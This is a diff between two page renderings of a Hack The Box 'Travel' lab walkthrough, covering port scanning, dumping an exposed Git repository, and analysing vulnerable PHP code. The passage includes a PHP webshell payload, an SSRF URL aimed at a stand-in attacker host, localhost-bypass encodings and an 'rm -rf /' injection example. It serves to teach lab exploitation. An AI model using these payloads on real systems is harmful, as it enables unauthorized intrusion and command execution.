ain-content","tabIndex":-1,"className":"article-main","children":[["$","article",null,{"className":"writing-article","children":[["$","header",null,{"className":"article-hero shell","children":[["$","div",null,{"className":"article-hero-copy","children":[["$","nav",null,{"className":"article-breadcrumb","aria-label":"Breadcrumb","children":[["$","$La",null,{"href":"/writing","children":"Writing"}],["$","span",null,{"aria-hidden":"true","children":"/"}],["$","$La",null,{"href":"/writing/?category=labs#writing-search-title","children":"Hack The Box"}]]}],["$","p",null,{"className":"page-eyebrow","children":"Hack The Box"}],["$","h1",null,{"children":"Hack The Box: Travel Walkthrough"}],["$","p",null,{"className":"article-dek","children":"An exposed Git repository documented an SSRF chain that poisoned memcache with a PHP object for code execution, a forgotten database backup yielded lynik-admin's SSH password, and LDAP write access added a sudo-group user with an attacker key."}],["$","aside",null,{"className":"article-signal-deck article-record-summary article-record-summary-htb","data-article-signal-kind":"lab","aria-label":"Article summary","children":[null,[["$","div",null,{"className":"article-record-summary-heading","children":[["$","span",null,{"children":"Authorized retired lab"}],["$","strong",null,{"children":"Travel"}],["$","small",null,{"children":"Linux · Hard"}]]}],["$","dl",null,{"children":[["$","div",null,{"children":[["$","dt",null,{"children":"Status"}],["$","dd",null,{"children":"Retired"}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Verified"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-07-12","children":"12 Jul 2026"}]}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Published"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-06-11T10:54:17.000Z","children":"11 Jun 2026"}]}]]}]]}],["$","div",null,{"className":"article-record-summary-source","children":[["$","span",null,{"children":["Abdullah Kareem",". This walkthrough covers an authorized lab. Use these techniques only on systems you own or are explicitly authorized to test."]}],["$","a",null,{"href":"https://www.hackthebox.com/machines/travel","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official machine page"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]],null,null]}]]}],["$","figure",null,{"className":"article-cover article-cover-machine","children":[["$","div",null,{"className":"article-cover-art","children":["$","img",null,{"src":"/writing/covers/hackthebox-travel-walkthrough.webp","width":300,"height":300,"alt":"Hack The Box Travel machine avatar","loading":"eager","decoding":"async","fetchPriority":"high"}]}],"$L2b"]}]]}],"$L2c","$L2d"]}],"$L2e"]}],"$L2f","$L30"]
-31:"ArticleReadingGuide"
-32:I[8945,["500","$8","851","$9"],"$31"]
-2b:["$","figcaption",null,{"children":[["$","span",null,{"children":"Official Travel machine artwork, used for identification. Hack The Box is not affiliated with CyberKareem."}],["$","a",null,{"href":"https://www.hackthebox.com/machines/travel","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official Hack The Box machine page"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]
-2c:["$","div",null,{"className":"article-rule"}]
-33:Ta56c,<p><strong>Machine:</strong> Travel<br><strong>OS:</strong> Linux (Ubuntu 20.04)<br><strong>Difficulty:</strong> Hard<br><strong>IP:</strong> <code>10.129.2.151</code><br><strong>Attacker:</strong> <code>10.10.14.6</code>  </p>
+21:[["$","header",null,{"className":"site-header","children":[["$","div",null,{"className":"shell header-inner","children":[["$","$Ld",null,{"className":"brand","href":"/","aria-label":"CyberKareem home","children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","nav",null,{"className":"desktop-nav","aria-label":"Primary navigation","children":[["$","$Ld","/projects",{"href":"/projects","aria-current":"$undefined","children":"Projects"}],["$","$Ld","/research",{"href":"/research","aria-current":"$undefined","children":"Research"}],["$","$Ld","/writing",{"href":"/writing","aria-current":"page","children":"Writing"}],["$","$Ld","/services",{"href":"/services","aria-current":"$undefined","children":"Services"}]]}],["$","a",null,{"className":"header-social","href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noopener noreferrer","children":["LinkedIn ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","$Ld",null,{"className":"utility-link","href":"/contact#professional-enquiries","aria-current":"$undefined","children":["Contact ",["$","span",null,{"aria-hidden":"true","children":"→"}]]}],["$","$Lf",null,{"items":["$0:t:t:d:r:props:children:1:props:children:1:props:children:5:props:children:props:notFound:0:0:props:children:0:props:children:4:props:items:0","$0:t:t:d:r:props:children:1:props:children:1:props:children:5:props:children:props:notFound:0:0:props:children:0:props:children:4:props:items:1","$0:t:t:d:r:props:children:1:props:children:1:props:children:5:props:children:props:notFound:0:0:props:children:0:props:children:4:props:items:2","$0:t:t:d:r:props:children:1:props:children:1:props:children:5:props:children:props:notFound:0:0:props:children:0:props:children:4:props:items:3","$0:t:t:d:r:props:children:1:props:children:1:props:children:5:props:children:props:notFound:0:0:props:children:0:props:children:4:props:items:4","$0:t:t:d:r:props:children:1:props:children:1:props:children:5:props:children:props:notFound:0:0:props:children:0:props:children:4:props:items:5"],"activePath":"/writing"}]]}],["$","progress",null,{"className":"article-reading-progress","max":100,"value":0,"aria-label":"Article reading progress"}]]}],["$","main",null,{"id":"main-content","tabIndex":-1,"className":"article-main","children":[["$","article",null,{"className":"writing-article","children":[["$","header",null,{"className":"article-hero shell","children":[["$","div",null,{"className":"article-hero-copy","children":[["$","nav",null,{"className":"article-breadcrumb","aria-label":"Breadcrumb","children":[["$","$Ld",null,{"href":"/writing","children":"Writing"}],["$","span",null,{"aria-hidden":"true","children":"/"}],["$","$Ld",null,{"href":"/writing/?category=labs#writing-finder","children":"Hack The Box"}]]}],["$","p",null,{"className":"page-eyebrow","children":"Hack The Box"}],["$","h1",null,{"children":[["$","span",null,{"className":"article-title-lead","children":"Hack The Box:"}],[" Travel Walkthrough"]]}],["$","p",null,{"className":"article-dek","children":"An exposed Git repository documented an SSRF chain that poisoned memcache with a PHP object for code execution, a forgotten database backup yielded lynik-admin's SSH password, and LDAP write access added a sudo-group user with an attacker key."}],["$","aside",null,{"className":"article-signal-deck article-record-summary article-record-summary-htb","data-article-signal-kind":"lab","aria-label":"Article summary","children":[null,[["$","div",null,{"className":"article-record-summary-heading","children":[["$","span",null,{"children":"Authorized retired lab"}],["$","strong",null,{"children":"Travel"}],["$","small",null,{"children":["Linux"," · ","Hard"]}]]}],["$","dl",null,{"children":[["$","div",null,{"children":[["$","dt",null,{"children":"Status"}],["$","dd",null,{"children":"Retired"}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Verified"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-07-12","children":"12 Jul 2026"}]}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Published"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-06-11T10:54:17.000Z","children":"11 Jun 2026"}]}]]}]]}],["$","div",null,{"className":"article-record-summary-source","children":[["$","span",null,{"children":["Abdullah Kareem",". This walkthrough covers an authorized lab. Use these techniques only on systems you own or are explicitly authorized to test."]}],["$","a",null,{"href":"https://www.hackthebox.com/machines/travel","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official machine page"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]],null,null]}]]}],["$","figure",null,{"className":"article-cover article-cover-machine","children":["$L2b","$L2c"]}]]}],"$L2d","$L2e"]}],"$L2f"]}],"$L30","$L31"]
+32:"ArticleReadingGuide"
+33:I[8725,["756","$2","851","$3"],"$32"]
+:HL["/writing/covers/hackthebox-travel-walkthrough.webp","image",{"fetchPriority":"high"}]
+2b:["$","div",null,{"className":"article-cover-art","children":["$","img",null,{"src":"/writing/covers/hackthebox-travel-walkthrough.webp","width":300,"height":300,"alt":"Hack The Box Travel machine avatar","loading":"eager","decoding":"async","fetchPriority":"high"}]}]
+2c:["$","figcaption",null,{"children":[["$","span",null,{"children":"Official Travel machine artwork, used for identification. Hack The Box is not affiliated with CyberKareem."}],["$","a",null,{"href":"https://www.hackthebox.com/machines/travel","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official Hack The Box machine page"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]
+2d:["$","div",null,{"className":"article-rule"}]
+34:Tc051,<p><strong>Machine:</strong> Travel<br><strong>OS:</strong> Linux (Ubuntu 20.04)<br><strong>Difficulty:</strong> Hard<br><strong>IP:</strong> <code>10.129.2.151</code><br><strong>Attacker:</strong> <code>10.10.14.6</code>  </p>
 <hr>
 <h2 id="introduction-the-big-picture">Introduction: The Big Picture</h2>
 <p>Travel starts by mapping the target's services, trust boundaries, and reachable networks.</p>
@@ -60,7 +64,7 @@ f:["$","span",null,{"children":"CyberKareem"}]
 </ul>
 <p>Travel is a useful machine because it teaches a <strong>chain of vulnerabilities</strong>. No single bug gives you root. Instead, you must connect several weaknesses:</p>
 <ol>
-<li><strong>Information Disclosure</strong> → Exposed <code>.git</code> directory leaks source code</li>
+<li><strong>Information Disclosure</strong> → Exposed <code class="article-code-short">.git</code> directory leaks source code</li>
 <li><strong>SSRF (Server-Side Request Forgery)</strong> → The RSS feed fetcher can talk to internal services</li>
 <li><strong>Cache Poisoning</strong> → We can write arbitrary data into memcache</li>
 <li><strong>PHP Deserialization</strong> → The cache stores serialized PHP objects that execute code when read</li>
@@ -79,50 +83,50 @@ f:["$","span",null,{"children":"CyberKareem"}]
 </ul>
 <p>Hackers don't guess. They enumerate systematically.</p>
 <h3 id="1-2-port-scanning-with-nmap">1.2 Port Scanning with Nmap</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 1"><code class="language-bash" data-language="bash">nmap -p- --min-rate 10000 10.129.2.151
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 1"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">nmap -p- --min-rate 10000 10.129.2.151
 </code></pre>
 <p><strong>What this does:</strong></p>
 <ul>
-<li><code>-p-</code> scans <strong>all 65,535 TCP ports</strong>. We don't assume only common ports matter. Developers often put services on high ports thinking they're hidden ("security through obscurity").</li>
-<li><code>--min-rate 10000</code> sends packets fast so the scan completes quickly.</li>
+<li><code class="article-code-short">-p-</code> scans <strong>all 65,535 TCP ports</strong>. We don't assume only common ports matter. Developers often put services on high ports thinking they're hidden ("security through obscurity").</li>
+<li><code><span class="whole-word">--min</span>-rate 10000</code> sends packets fast so the scan completes quickly.</li>
 </ul>
 <p><strong>Operational lesson:</strong>
 Many beginners only scan the top 1000 ports. On a real engagement, that's how you miss management interfaces, backup services, or Docker APIs sitting on port 2375 or 8080.</p>
 <p><strong>Results:</strong></p>
-<pre tabindex="0" aria-label="Code or terminal block 2"><code>PORT    STATE SERVICE
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 2"><span class="article-code-toolbar" data-language="text"></span><code>PORT    STATE SERVICE
 22/tcp  open  ssh
 80/tcp  open  http
 443/tcp open  https
 </code></pre>
 <p>Only three ports. SSH is rarely the initial entry point on modern boxes (it requires credentials or key-based auth), so we focus on <strong>HTTP and HTTPS</strong>.</p>
 <h3 id="1-3-service-version-detection">1.3 Service Version Detection</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 3"><code class="language-bash" data-language="bash">nmap -p 22,80,443 -sV -sC 10.129.2.151
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 3"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">nmap -p 22,80,443 -sV -sC 10.129.2.151
 </code></pre>
 <p><strong>What this does:</strong></p>
 <ul>
-<li><code>-sV</code> probes services to determine version numbers (e.g., nginx 1.17.6, OpenSSH 8.2p1)</li>
-<li><code>-sC</code> runs default NSE (Nmap Scripting Engine) scripts</li>
+<li><code class="article-code-short">-sV</code> probes services to determine version numbers (e.g., nginx 1.17.6, OpenSSH 8.2p1)</li>
+<li><code class="article-code-short">-sC</code> runs default NSE (Nmap Scripting Engine) scripts</li>
 </ul>
 <p>
 Version information narrows the relevant vulnerability and configuration checks. Here, the nginx and WordPress versions help define the plausible attack paths.</p>
 <p><strong>Critical Discovery - SSL Certificate SANs:</strong></p>
-<pre tabindex="0" aria-label="Code or terminal block 4"><code>ssl-cert: Subject: commonName=www.travel.htb
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 4"><span class="article-code-toolbar" data-language="text"></span><code>ssl-cert: Subject: commonName=www.travel.htb
 Subject Alternative Name: DNS:www.travel.htb, DNS:blog.travel.htb, DNS:blog-dev.travel.htb
 </code></pre>
 <h3 id="1-4-virtual-hosts-the-hidden-websites">1.4 Virtual Hosts: The Hidden Websites</h3>
 <p><strong>What is a virtual host?</strong>
-Web servers like nginx and Apache can host <strong>multiple websites on the same IP address</strong> by looking at the <code>Host</code> header in HTTP requests. The certificate just told us there are <strong>three different websites</strong> on this one IP.</p>
+Web servers like nginx and Apache can host <strong>multiple websites on the same IP address</strong> by looking at the <code class="article-code-short">Host</code> header in HTTP requests. The certificate just told us there are <strong>three different websites</strong> on this one IP.</p>
 <p>
 The main site (<code>www.travel.htb</code>) might be a polished production site with heavy security. But <code>blog-dev.travel.htb</code> sounds like a <strong>development environment</strong> - and dev environments are often less secure, contain debugging features, or leak source code.</p>
 <p><strong>Adding hosts to /etc/hosts:</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 5"><code class="language-bash" data-language="bash">echo "10.129.2.151    travel.htb www.travel.htb blog.travel.htb blog-dev.travel.htb" | sudo tee -a /etc/hosts
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 5"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">echo "10.129.2.151    travel.htb www.travel.htb blog.travel.htb blog-dev.travel.htb" | sudo tee -a /etc/hosts
 </code></pre>
 <p><strong>Why <code>/etc/hosts</code>?</strong>
 Your computer needs to resolve hostnames to IPs. Since this is a lab environment without public DNS, we manually map them. Without this, <code>curl http://blog.travel.htb</code> wouldn't know where to go.</p>
 <h3 id="1-5-enumerating-each-virtual-host">1.5 Enumerating Each Virtual Host</h3>
-<h4 id="www-travel-htb"><span class="article-lab-address">Www.travel.htb<span> (lab-only address)</span></span></h4>
+<h4 id="www-travel-htb"><span class="article-lab-address">www.travel.htb</span></h4>
 <p>A static "coming soon" travel site. Non-functional links. We note it but move on.</p>
-<h4 id="blog-travel-htb">Blog.travel.htb</h4>
+<h4 id="blog-travel-htb">blog.travel.htb</h4>
 <p>A <strong>WordPress 5.4</strong> blog. WordPress means:</p>
 <ul>
 <li>A database (usually MySQL/MariaDB)</li>
@@ -130,8 +134,8 @@ Your computer needs to resolve hostnames to IPs. Since this is a lab environment
 <li>User accounts</li>
 <li>An admin panel at <code>/wp-admin/</code></li>
 </ul>
-<p>We note the mention of an "Awesome RSS" feature and a TODO comment about copying from <code>-dev</code> to <code>-prod</code>.</p>
-<h4 id="blog-dev-travel-htb">Blog-dev.travel.htb</h4>
+<p>We note the mention of an "Awesome RSS" feature and a TODO comment about copying from <code class="article-code-short">-dev</code> to <code class="article-code-short">-prod</code>.</p>
+<h4 id="blog-dev-travel-htb">blog-dev.travel.htb</h4>
 <p><strong>HTTP 403 Forbidden.</strong> </p>
 <p> A 403 is <strong>NOT a dead end</strong>. It means "you can't list the directory," not "there's nothing here." Many attackers give up at 403. The good ones dig deeper.</p>
 <hr>
@@ -139,29 +143,29 @@ Your computer needs to resolve hostnames to IPs. Since this is a lab environment
 <h3 id="2-1-why-we-directory-scan">2.1 Why We Directory-Scan</h3>
 <p>Even if a site returns 403 on the root, there might be <strong>specific files or directories</strong> accessible. Common ones:</p>
 <ul>
-<li><code>/.git/</code> : Git version control metadata</li>
-<li><code>/backup/</code>, <code>/old/</code>, <code>/test/</code> : Forgotten copies</li>
-<li><code>/.env</code>, <code>/config.php</code> : Configuration leaks</li>
-<li><code>/robots.txt</code> : Tells us what the site owner is hiding</li>
+<li><code class="article-code-short">/.git/</code>: Git version control metadata</li>
+<li><code class="article-code-short">/backup/</code>, <code class="article-code-short">/old/</code>, <code class="article-code-short">/test/</code>: Forgotten copies</li>
+<li><code class="article-code-short">/.env</code>, <code>/config.php</code>: Configuration leaks</li>
+<li><code>/robots.txt</code>: Tells us what the site owner is hiding</li>
 </ul>
 <h3 id="2-2-finding-git-with-gobuster">2.2 Finding .git with Gobuster</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 6"><code class="language-bash" data-language="bash">gobuster dir -u http://blog-dev.travel.htb -w /usr/share/wordlists/seclists/Discovery/Web-Content/common.txt
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 6"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">gobuster dir -u http://blog-dev.travel.htb -w /usr/share/wordlists/seclists/Discovery/Web-Content/common.txt
 </code></pre>
 <p><strong>Discovery:</strong> <code>/.git/HEAD</code> returns HTTP 200.</p>
 <p><strong>What is <code>.git/HEAD</code>?</strong>
-Git stores repository metadata in a <code>.git</code> folder. <code>HEAD</code> is a small text file that points to the current branch (e.g., <code>ref: refs/heads/master</code>). If you can read this file, the <strong>entire <code>.git</code> directory might be downloadable</strong>.</p>
+Git stores repository metadata in a <code class="article-code-short">.git</code> folder. <code class="article-code-short">HEAD</code> is a small text file that points to the current branch (e.g., <code>ref: refs/heads/master</code>). If you can read this file, the <strong>entire <code class="article-code-short">.git</code> directory might be downloadable</strong>.</p>
 <p><strong>Why developers expose .git:</strong>
-They deploy by running <code>git clone</code> or copying files but forget to remove <code>.git</code>. They might think <code>.htaccess</code> protects it, but misconfigurations happen constantly. This is one of the most common and critical vulnerabilities in web applications.</p>
+They deploy by running <code>git clone</code> or copying files but forget to remove <code class="article-code-short">.git</code>. They might think <code>.htaccess</code> protects it, but misconfigurations happen constantly. This is one of the most common and critical vulnerabilities in web applications.</p>
 <h3 id="2-3-dumping-the-git-repository">2.3 Dumping the Git Repository</h3>
-<p>We use <code>git-dumper</code>, a tool specifically designed to reconstruct a Git repository from an exposed <code>.git</code> folder:</p>
-<pre tabindex="0" aria-label="bash code or terminal block 7"><code class="language-bash" data-language="bash">git clone https://github.com/arthaud/git-dumper.git
+<p>We use <code>git-dumper</code>, a tool specifically designed to reconstruct a Git repository from an exposed <code class="article-code-short">.git</code> folder:</p>
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 7"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">git clone https://github.com/arthaud/git-dumper.git
 pip3 install PySocks dulwich
 python3 git-dumper/git_dumper.py http://blog-dev.travel.htb/ gitsource
 </code></pre>
 <p><strong>How git-dumper works:</strong>
 It walks the Git object database (<code>.git/objects/</code>), downloads all commits, trees, and blobs, then reconstructs the file system. Git is a <strong>content-addressable filesystem</strong> - every file version is stored as a hash. If we have all the hashes, we have all the history.</p>
 <h3 id="2-4-restoring-deleted-files">2.4 Restoring Deleted Files</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 8"><code class="language-bash" data-language="bash">cd gitsource
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 8"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">cd gitsource
 git checkout -- .
 </code></pre>
 <p><strong>Why this step?</strong>
@@ -175,7 +179,7 @@ The repository might have files that were committed but later deleted from the w
 <hr>
 <h2 id="phase-3-source-code-analysis-understanding-the-application">Phase 3: Source Code Analysis: Understanding the Application</h2>
 <h3 id="3-1-readme-md-the-developer-s-notes">3.1 README.md: The Developer's Notes</h3>
-<pre tabindex="0" aria-label="markdown code or terminal block 9"><code class="language-markdown" data-language="markdown"># Rss Template Extension
+<pre data-code-bar role="group" tabindex="0" aria-label="markdown code, block 9"><span class="article-code-toolbar" data-language="markdown"></span><code class="language-markdown" data-language="markdown"># Rss Template Extension
 Allows rss-feeds to be shown on a custom wordpress page.
 
 ## Setup
@@ -194,13 +198,13 @@ Allows rss-feeds to be shown on a custom wordpress page.
 <p><strong>Key Intelligence:</strong></p>
 <ol>
 <li>These files belong to a WordPress theme (<code>twentytwenty</code>)</li>
-<li>There's a <code>logs</code> directory we might be able to write to</li>
+<li>There's a <code class="article-code-short">logs</code> directory we might be able to write to</li>
 <li>Caching was added (where? how?)</li>
-<li><strong>Logging is unfinished</strong> : this often means half-implemented features with security holes</li>
+<li><strong>Logging is unfinished</strong>: this often means half-implemented features with security holes</li>
 </ol>
 <h3 id="3-2-rss-template-php-the-rss-feed-parser">3.2 rss_template.php: The RSS Feed Parser</h3>
 <p>This file creates the <code>/awesome-rss/</code> page on the blog. Break it down:</p>
-<pre tabindex="0" aria-label="php code or terminal block 10"><code class="language-php" data-language="php">function get_feed($url){
+<pre data-code-bar role="group" tabindex="0" aria-label="php code, block 10"><span class="article-code-toolbar" data-language="php"></span><code class="language-php" data-language="php">function get_feed($url){
     require_once ABSPATH . '/wp-includes/class-simplepie.php';
     $simplepie = new SimplePie();
     $simplepie-&gt;set_cache_location('memcache://127.0.0.1:11211/?timeout=60&amp;prefix=xct_');
@@ -214,10 +218,10 @@ Allows rss-feeds to be shown on a custom wordpress page.
 <li>It uses <strong>SimplePie</strong>, a popular PHP RSS parser</li>
 <li>It caches feed data in <strong>memcache</strong> on <code>127.0.0.1:11211</code></li>
 <li>Cache expires after <strong>60 seconds</strong></li>
-<li>Cache keys are prefixed with <strong><code>xct_</code></strong></li>
+<li>Cache keys are prefixed with <strong><code class="article-code-short">xct_</code></strong></li>
 </ul>
 <p><strong>The URL Logic:</strong></p>
-<pre tabindex="0" aria-label="php code or terminal block 11"><code class="language-php" data-language="php">$url = $_SERVER['QUERY_STRING'];
+<pre data-code-bar role="group" tabindex="0" aria-label="php code, block 11"><span class="article-code-toolbar" data-language="php"></span><code class="language-php" data-language="php">$url = $_SERVER['QUERY_STRING'];
 if(strpos($url, "custom_feed_url") !== false){
     $tmp = (explode("=", $url));
     $url = end($tmp);
@@ -226,12 +230,12 @@ if(strpos($url, "custom_feed_url") !== false){
 }
 </code></pre>
 <p><strong>Why this is dangerous:</strong>
-If the query string contains <code>custom_feed_url</code>, it splits by <code>=</code> and takes the <strong>last part</strong> as the URL. This means:</p>
-<pre tabindex="0" aria-label="Code or terminal block 12"><code>?custom_feed_url&amp;url=http://attacker.com/feed
+If the query string contains <code>custom_feed_url</code>, it splits by <code class="article-code-short">=</code> and takes the <strong>last part</strong> as the URL. This means:</p>
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 12"><span class="article-code-toolbar" data-language="text"></span><code>?custom_feed_url&amp;url=http://attacker.com/feed
 </code></pre>
-<p>The <code>$url</code> becomes <code>http://attacker.com/feed</code>.</p>
-<p><strong>The <code>debug</code> parameter:</strong></p>
-<pre tabindex="0" aria-label="php code or terminal block 13"><code class="language-php" data-language="php">&lt;!--
+<p>The <code class="article-code-short">$url</code> becomes <code>http://attacker.com/feed</code>.</p>
+<p><strong>The <code class="article-code-short">debug</code> parameter:</strong></p>
+<pre data-code-bar role="group" tabindex="0" aria-label="php code, block 13"><span class="article-code-toolbar" data-language="php"></span><code class="language-php" data-language="php">&lt;!--
 DEBUG
 &lt;?php
 if (isset($_GET['debug'])){
@@ -240,11 +244,11 @@ if (isset($_GET['debug'])){
 ?&gt;
 --&gt;
 </code></pre>
-<p>When <code>?debug</code> is passed, it includes <code>debug.php</code>, which shows cached memcache data. This is our <strong>reconnaissance tool</strong> for the attack.</p>
+<p>When <code class="article-code-short">?debug</code> is passed, it includes <code>debug.php</code>, which shows cached memcache data. This is our <strong>reconnaissance tool</strong> for the attack.</p>
 <h3 id="3-3-template-php-the-security-layer">3.3 template.php: The "Security" Layer</h3>
 <p>This file has two critical parts:</p>
-<h4 id="part-a-safe-the-input-filter">Part A: <code>safe()</code> - The Input Filter</h4>
-<pre tabindex="0" aria-label="php code or terminal block 14"><code class="language-php" data-language="php">function safe($url)
+<h4 id="part-a-safe-the-input-filter">Part A: <code class="article-code-short">safe()</code> - The Input Filter</h4>
+<pre data-code-bar role="group" tabindex="0" aria-label="php code, block 14"><span class="article-code-toolbar" data-language="php"></span><code class="language-php" data-language="php">function safe($url)
 {
     $tmpUrl = urldecode($url);
     if(strpos($tmpUrl, "file://") !== false or strpos($tmpUrl, "@") !== false)
@@ -265,8 +269,8 @@ if (isset($_GET['debug'])){
 </code></pre>
 <p><strong>What the developer was trying to do:</strong></p>
 <ul>
-<li>Block <code>file://</code> and <code>@</code> to prevent Local File Inclusion (LFI)</li>
-<li>Block <code>-o</code> and <code>-F</code> to prevent curl command injection</li>
+<li>Block <code class="article-code-short">file://</code> and <code class="article-code-short">@</code> to prevent Local File Inclusion (LFI)</li>
+<li>Block <code class="article-code-short">-o</code> and <code class="article-code-short">-F</code> to prevent curl command injection</li>
 <li>Block <code>localhost</code> and <code>127.0.0.1</code> to prevent SSRF to internal services</li>
 </ul>
 <p><strong>Why it fails (The reasoning):</strong>
@@ -277,11 +281,11 @@ Input validation is hard. The developer used a <strong>blocklist</strong> ("deny
 <ul>
 <li><code>0x7f000001</code> (hexadecimal)</li>
 <li><code>0177.0.0.1</code> (octal)</li>
-<li><code>127.1</code> (short form)</li>
+<li><code class="article-code-short">127.1</code> (short form)</li>
 </ul>
-<p>This is a fundamental lesson: <strong>Do not trust user input.</strong> And Do not assume a simple string check is sufficient for security.</p>
+<p>This is a fundamental lesson: <strong>Do not trust user input.</strong> And never assume a simple string check is sufficient for security.</p>
 <h4 id="part-b-url-get-contents-the-command-execution">Part B: <code>url_get_contents()</code> - The Command Execution</h4>
-<pre tabindex="0" aria-label="php code or terminal block 15"><code class="language-php" data-language="php">function url_get_contents ($url) {
+<pre data-code-bar role="group" tabindex="0" aria-label="php code, block 15"><span class="article-code-toolbar" data-language="php"></span><code class="language-php" data-language="php">function url_get_contents ($url) {
     $url = safe($url);
     $url = escapeshellarg($url);
     $pl = "curl ".$url;
@@ -291,14 +295,14 @@ Input validation is hard. The developer used a <strong>blocklist</strong> ("deny
 </code></pre>
 <p><strong>What's happening:</strong></p>
 <ol>
-<li>The URL goes through <code>safe()</code></li>
+<li>The URL goes through <code class="article-code-short">safe()</code></li>
 <li><code>escapeshellarg()</code> wraps it in single quotes</li>
 <li>It's passed to <code>shell_exec()</code> as part of a curl command</li>
 </ol>
 <p><strong>Why <code>escapeshellarg</code> doesn't save us:</strong>
-<code>escapeshellarg</code> prevents command injection (you can't do <code>; rm -rf /</code>), but it <strong>doesn't prevent SSRF</strong>. The URL is still passed to curl, and curl supports many protocols besides HTTP: <code>ftp://</code>, <code>dict://</code>, <code>gopher://</code>, <code>file://</code> (if not blocked), etc.</p>
+<code>escapeshellarg</code> prevents command injection (you can't do <code>; rm <span class="whole-word">-rf</span> /</code>), but it <strong>doesn't prevent SSRF</strong>. The URL is still passed to curl, and curl supports many protocols besides HTTP: <code class="article-code-short">ftp://</code>, <code class="article-code-short">dict://</code>, <code>gopher://</code>, <code class="article-code-short">file://</code> (if not blocked), etc.</p>
 <h4 id="part-c-templatehelper-the-deserialization-gadget">Part C: <code>TemplateHelper</code> - The Deserialization Gadget</h4>
-<pre tabindex="0" aria-label="php code or terminal block 16"><code class="language-php" data-language="php">class TemplateHelper
+<pre data-code-bar role="group" tabindex="0" aria-label="php code, block 16"><span class="article-code-toolbar" data-language="php"></span><code class="language-php" data-language="php">class TemplateHelper
 {
     private $file;
     private $data;
@@ -328,14 +332,14 @@ In PHP, <code>__wakeup()</code> is a <strong>magic method</strong> that runs aut
 <p><strong>The Attack Idea:</strong>
 If we can make the server deserialize a <code>TemplateHelper</code> object where:</p>
 <ul>
-<li><code>$file</code> = <code>shell.php</code></li>
-<li><code>$data</code> = <code>&lt;?php system($_REQUEST['cmd']); ?&gt;</code></li>
+<li><code class="article-code-short">$file</code> = <code>shell.php</code></li>
+<li><code class="article-code-short">$data</code> = <code>&lt;?php system($_REQUEST['cmd']); ?&gt;</code></li>
 </ul>
-<p>Then <code>__wakeup()</code> will call <code>init()</code>, which will write our webshell to:</p>
-<pre tabindex="0" aria-label="Code or terminal block 17"><code>__DIR__.'/logs/'.$this-&gt;file
+<p>Then <code>__wakeup()</code> will call <code class="article-code-short">init()</code>, which will write our webshell to:</p>
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 17"><span class="article-code-toolbar" data-language="text"></span><code>__DIR__.'/logs/'.$this-&gt;file
 </code></pre>
 <p>Since <code>template.php</code> is in <code>wp-content/themes/twentytwenty/</code>, the shell goes to:</p>
-<pre tabindex="0" aria-label="Code or terminal block 18"><code>/wp-content/themes/twentytwenty/logs/shell.php
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 18"><span class="article-code-toolbar" data-language="text"></span><code>/wp-content/themes/twentytwenty/logs/shell.php
 </code></pre>
 <hr>
 <h2 id="phase-4-exploiting-the-vulnerability-chain">Phase 4: Exploiting the Vulnerability Chain</h2>
@@ -351,7 +355,7 @@ If we can make the server deserialize a <code>TemplateHelper</code> object where
 </ol>
 <h3 id="4-2-why-gopher-and-not-http">4.2 Why Gopher and Not HTTP?</h3>
 <p>If we tried to use <code>http://127.0.0.1:11211/</code>, curl would send:</p>
